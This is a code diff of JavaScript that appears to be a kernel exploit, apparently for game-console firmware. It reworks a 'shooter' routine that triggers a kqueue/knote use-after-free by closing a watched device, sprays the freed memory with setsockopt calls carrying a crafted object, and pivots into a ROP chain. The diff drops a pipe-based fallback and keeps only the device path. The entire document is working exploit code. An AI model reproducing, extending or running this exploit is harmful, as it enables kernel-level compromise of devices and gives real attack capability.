@@ -324,152 +324,59 @@ function makeChain(buf, gad) {
 }
 
 function shooter(gad) {
-  const s = {
-    g: gad, fired: 0, sprayed: 0, devs: [], queues: [],
-    sockaddr: alloc(16),
-  };
+  const s = { g: gad, fired: 0, sprayed: 0, devs: [], queues: [], sockaddr: alloc(16) };
   const bs = [16, 2, 0x04, 0xD2, 0x0a, 0, 0, 1];
   for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i];
-
   s.hold = function (path) {
-    // try O_RDONLY first; some fw builds need O_RDWR (2) for the clone node
     let fd = sc(S.open, cstr(path).at, 0).i32;
     if (fd < 0 && path === "/dev/dipsw") fd = sc(S.open, cstr(path).at, 2).i32;
     if (fd >= 0) this.devs.push(fd);
     return fd;
   };
-
   s.take = function (build, room) {
     this.why = null;
-
-    const unit = this.fired;
-    STATE.units[unit] = true;
-    this.fired++;
-
-    // --- choose UAF path: device-based (original afterglow style) or pipe fallback ---
-    const useDevice = !!_kqDevice;
-    let watched = -1;
-    let doomed = -1;
-    let pipeR = -1, pipeW = -1;
-
-    if (useDevice) {
-      // DEVICE PATH: open device → kevent → close device (frees private data, knote survives)
-      say("    [take] device path: " + _kqDevice);
-      const devFd = sc(S.open, cstr(_kqDevice).at, 0).i32;
-      if (devFd < 0) {
-        this.why = "device open failed: " + _kqDevice + " errno=" + host().errno();
-        return null;
-      }
-      say("    [take] step 1: device fd=" + devFd);
-      watched = devFd;
-      doomed = devFd;
-      // don't push to devs — we close doomed explicitly below
-    } else {
-      // PIPE FALLBACK: pipe → dup → kevent → close dup (frees knote — wrong zone, spray will miss)
-      say("    [take] pipe fallback (no kqfilter device found)");
-      say("    [take] step 1: pipe() ...");
-      const pipeBuf = alloc(8);
-      const pipeRv = sc(S.pipe, pipeBuf.at).i32;
-      if (pipeRv < 0) {
-        this.why = "pipe failed errno=" + host().errno();
-        return null;
-      }
-      pipeR = pipeBuf.dv.getInt32(0, true);
-      pipeW = pipeBuf.dv.getInt32(4, true);
-      say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
-      this.devs.push(pipeR);
-      this.devs.push(pipeW);
-
-      say("    [take] step 2: dup read-end for doomed ...");
-      doomed = sc(S.dup, pipeR).i32;
-      say("    [take] step 2: doomed fd=" + doomed);
-      if (doomed < 0) {
-        this.why = "dup failed errno=" + host().errno();
-        return null;
-      }
-      watched = doomed;
-    }
-
-    say("    [take] step 3: kqueue ...");
-    const q = sc(S.kqueue).i32;
-    say("    [take] step 3: kqueue fd=" + q);
-    if (q < 0) {
-      this.why = "kqueue() failed errno=" + host().errno();
+    const unit = this.fired; STATE.units[unit] = true; this.fired++;
+    if (!_kqDevice) {
+      this.why = "no reclaimable kqfilter device on this fw (pipe knote is UMA-zone, not sprayable)";
+      say("    [take] ABORT: " + this.why);
       return null;
     }
+    say("    [take] device path: " + _kqDevice + " filter=" + (_kqFilter === 0xFFFF ? "READ" : "WRITE"));
+    let devFd = sc(S.open, cstr(_kqDevice).at, 0).i32;
+    if (devFd < 0) devFd = sc(S.open, cstr(_kqDevice).at, 2).i32;
+    if (devFd < 0) { this.why = "device open failed " + _kqDevice + " errno=" + host().errno(); return null; }
+    const watched = devFd, doomed = devFd;
+    const q = sc(S.kqueue).i32;
+    if (q < 0) { this.why = "kqueue failed errno=" + host().errno(); return null; }
     this.queues.push(q);
     const ev = alloc(32);
     const arm = function () {
       ev.dv.setUint32(0, watched >>> 0, true);
       ev.dv.setUint32(4, 0, true);
-      ev.dv.setUint16(8, 0xFFFF, true);
+      ev.dv.setUint16(8, _kqFilter & 0xFFFF, true);
       ev.dv.setUint16(10, 0x0001, true);
       ev.dv.setUint32(12, 0, true);
       ev.u8.fill(0, 16, 32);
       return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
     };
-    say("    [take] step 4: kevent arm ...");
     const armed = arm();
-    say("    [take] step 4: armed rv=" + armed);
-    if (armed !== 0) {
-      this.why = "kevent would not arm, rv=" + armed
-                 + " errno " + host().errno();
-      return null;
-    }
-    say("    [take] all guards passed (" + (useDevice ? "device" : "pipe") + "), proceeding to spray");
-
-    const rop = alloc(room || 0x400);
-    const frame = alloc(0x100);
-    wipe(frame, 0x100);
-    const c = makeChain(rop, this.g);
-    c.num(0);
-    build(c);
-    c.seal();
+    if (armed !== 0) { this.why = "kevent would not arm rv=" + armed + " errno=" + host().errno(); return null; }
+    const rop = alloc(room || 0x400); const frame = alloc(0x100); wipe(frame, 0x100);
+    const c = makeChain(rop, this.g); c.num(0); build(c); c.seal();
     pokeAt(frame, 0x38, rop.at);
-
-    const body = alloc(TUNE.object);
-    wipe(body, TUNE.object);
-    pokeAt(body, 0x38, this.g.pivot);
-    pokeAt(body, 0x58, frame.at);
-
+    const body = alloc(TUNE.object); wipe(body, TUNE.object);
+    pokeAt(body, 0x38, this.g.pivot); pokeAt(body, 0x58, frame.at);
     const req = alloc(40);
-    req.dv.setUint32(0, 1, true);
-    req.dv.setUint32(4, 0, true);
-    pokeAt(req, 8, this.sockaddr.at);
-    req.dv.setUint32(16, 16, true);
-    pokeAt(req, 24, body.at);
-    req.dv.setUint32(32, TUNE.object, true);
-
-    // seed dups: only meaningful for pipe path (heap grooming around pipe knote)
-    if (!useDevice) {
-      const want = TUNE.seed;
-      for (let i = 0; i < want; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d < 0) break;
-        this.devs.push(d);
-        STATE.clones++;
-      }
-    }
-
+    req.dv.setUint32(0, 1, true); req.dv.setUint32(4, 0, true);
+    pokeAt(req, 8, this.sockaddr.at); req.dv.setUint32(16, 16, true);
+    pokeAt(req, 24, body.at); req.dv.setUint32(32, TUNE.object, true);
     const socks = [];
-    for (let i = 0; i < TUNE.sprays; i++) {
-      const fd = sc(S.socket, 2, 2, 0).i32;
-      if (fd < 0) break;
-      socks.push(fd);
-    }
-
-    const hh = host();
-    const stub = stubFor(S.setsockopt);
-    
+    for (let i = 0; i < TUNE.sprays; i++) { const fd = sc(S.socket, 2, 2, 0).i32; if (fd < 0) break; socks.push(fd); }
+    const hh = host(); const stub = stubFor(S.setsockopt);
     if (STATE.batch === undefined && hh.prepareMany && stub) {
       STATE.batch = 0;
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
-        try {
-          const probeCalls = [];
-          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
-          hh.prepareMany(probeCalls);
-          STATE.batch = n; break;
-        } catch (e) { }
+        try { const pc = []; for (let i = 0; i < n; i++) pc.push([stub, [0, 17, 128, req.at, 40]]); hh.prepareMany(pc); STATE.batch = n; break; } catch (e) {}
       }
       say("    rop stack takes " + STATE.batch + " calls per entry");
     }
@@ -478,37 +385,21 @@ function shooter(gad) {
     if (batch) {
       const calls = [];
       for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
-      for (let i = 0; i < calls.length; i += batch) {
-        fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
-      }
+      for (let i = 0; i < calls.length; i += batch) fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
       hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
     }
-
     const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     sc(S.close, doomed);
-    if (batch) {
-      for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
-    } else {
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
-    }
+    if (batch) { for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]); }
+    else { for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40); }
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    this.window = t1 - t0;
-    this.batched = batch;
-    if (!useDevice) {
-      for (let i = 0; i < TUNE.spare; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d >= 0) this.devs.push(d);
-      }
-    }
-
-    this.sprayed = socks.length;
+    this.window = t1 - t0; this.batched = batch; this.sprayed = socks.length;
     const r = arm();
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
-    say("    window " + this.window.toFixed(2) + " ms for " + socks.length
-        + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
+    say("    window " + this.window.toFixed(2) + " ms for " + socks.length +
+        " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
     return r;
   };
-
   return s;
 }
 
